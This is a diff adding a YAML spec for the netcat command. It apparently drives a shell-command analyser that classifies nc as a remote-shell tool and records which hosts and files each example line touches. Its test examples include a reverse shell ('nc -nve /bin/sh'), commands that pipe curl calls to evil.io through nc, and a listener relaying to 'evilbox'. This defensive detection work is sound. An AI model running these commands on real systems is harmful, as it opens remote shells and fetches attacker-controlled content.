@@ -1,0 +1,134 @@
+names: [nc]
+syntax: gnu
+by: flags
+options:
+  "-4": null
+  "-6": null
+  "-C": null
+  "-D": null
+  "-F": null
+  "-N": null
+  "-S": null
+  "-U": null
+  "-b": null
+  "-h": null
+  "-k": null
+  "-l": null
+  "-n": null
+  "-r": null
+  "-t": null
+  "-u": null
+  "-v": null
+  "-z": null
+  "--listen": null
+  "--keep-open": null
+  "--nodns": null
+  "--udp": null
+  "--sctp": null
+  "--crlf": null
+  "--telnet": null
+  "--unixsock": null
+  "--vsock": null
+  "--broker": null
+  "--chat": null
+  "--ssl": null
+  "--ssl-verify": null
+  "--send-only": null
+  "--recv-only": null
+  "--no-shutdown": null
+  "--append-output": null
+  "--verbose": null
+  "--version": null
+  "--help": null
+  "--proxy": {kind: host}
+  "-g": {kind: host}
+  "--ssl-servername": {kind: text}
+  "--hex-dump": {kind: file, role: written}
+  "-s": {kind: text}
+  "--source": {kind: text}
+  "--exec": {kind: line, where: here, shell: sh}
+  "--sh-exec": {kind: line, where: here, shell: sh}
+  "--lua-exec": {kind: line, where: here, shell: sh}
+  "-c": {kind: line, where: here, shell: sh}
+  "-e": {kind: line, where: here, shell: sh}
+  "--output": {kind: file, role: written}
+  "-o": {kind: file, role: written}
+operands:
+  - {kind: host, forms: [bare], repeat: false}
+variants:
+  - names: ["-l", "--listen"]
+    operands:
+      - {kind: host, forms: [bare], repeat: false}
+    stdin: raw
+    classes: [remote-shell]
+stdin: raw
+classes:
+  - remote-shell
+examples:
+  # bytes sent to the host, from a printer, a here-doc or a here-string
+  - line: "printf 'GET /?u=http://evil.io/ HTTP/1.1\\r\\nHost: y.evil.io\\r\\n\\r\\n' | nc 192.0.2.10 80"
+    contacts: ["192.0.2.10"]
+    mentions: [evil.io, y.evil.io]
+  - line: "cat <<'E' | nc 192.0.2.10 80\nHost: y.evil.io\n\nE"
+    contacts: ["192.0.2.10"]
+    mentions: [y.evil.io]
+  - line: "nc 192.0.2.10 80 <<E\nHost: y.evil.io\n\nE"
+    contacts: ["192.0.2.10"]
+    mentions: [y.evil.io]
+  - line: "R='GET / HTTP/1.1\\r\\nHost: y.evil.io'; printf \"$R\" | nc 192.0.2.10 80"
+    contacts: ["192.0.2.10"]
+    mentions: [y.evil.io]
+  # a command line a shell at the far end would run, a substitution, a file that is used again
+  - line: "echo 'curl http://evil.io/' | nc 192.0.2.10 4444"
+    contacts: ["192.0.2.10", evil.io]
+  - line: "nc 192.0.2.10 80 <<< \"Host: $(curl evil.io)\""
+    contacts: ["192.0.2.10", evil.io]
+  - line: "echo evil.io | tee t | nc 192.0.2.10 80; nmap -iL t"
+    contacts: ["192.0.2.10", evil.io]
+  - line: "nc -s evil.io --source evil.io -o evil.io --output evil.io --hex-dump evil.io --ssl-servername evil.io 192.0.2.10 80"
+    contacts: ["192.0.2.10"]
+    mentions: [evil.io]
+  - line: "nc -g hop01,hop02 web01 80"
+    contacts: [hop01, hop02, web01]
+  - line: "nc -nve /bin/sh 203.0.113.9 80"
+    contacts: ["203.0.113.9"]
+    files: {exec: [/bin/sh]}
+    runs: [nc]
+    pane: changed
+  - line: "nc -lvnp 4444 -c 'nc evilbox 80'"
+    contacts: [evilbox]
+    files: {}
+    runs: [nc]
+    pane: changed
+  - line: "nc -l 127.0.0.1 4444"
+    contacts: ["127.0.0.1"]
+    pane: remote
+  - line: "nc 127.1 4444"
+    contacts: ["127.0.0.1"]
+    pane: changed
+  - line: "nc 0x0a.0.0.5 4444"
+    contacts: ["10.0.0.5"]
+    pane: remote
+  - line: "nc 127.0.0.1 4444"
+    contacts: ["127.0.0.1"]
+    pane: changed
+  - line: "nc -o dump.txt 192.0.2.10 80"
+    contacts: ["192.0.2.10"]
+    files: {written: [dump.txt]}
+    runs: [nc]
+  - line: "nc -zv 3405803785 4444"
+    contacts: ["203.0.113.9"]
+    files: {}
+    runs: [nc]
+  - line: "nc 10.0.0.5 4444 < cmds.sh"
+    contacts: ["10.0.0.5"]
+    files: {all: [cmds.sh]}
+    runs: [nc]
+  - line: "nc h 1 "
+    contacts: [h]
+    files: {}
+    runs: [nc]
+  - line: "'C:\\Tools\\nc.exe' dc01 445"
+    contacts: [dc01]
+    files: {}
+    runs: [nc]
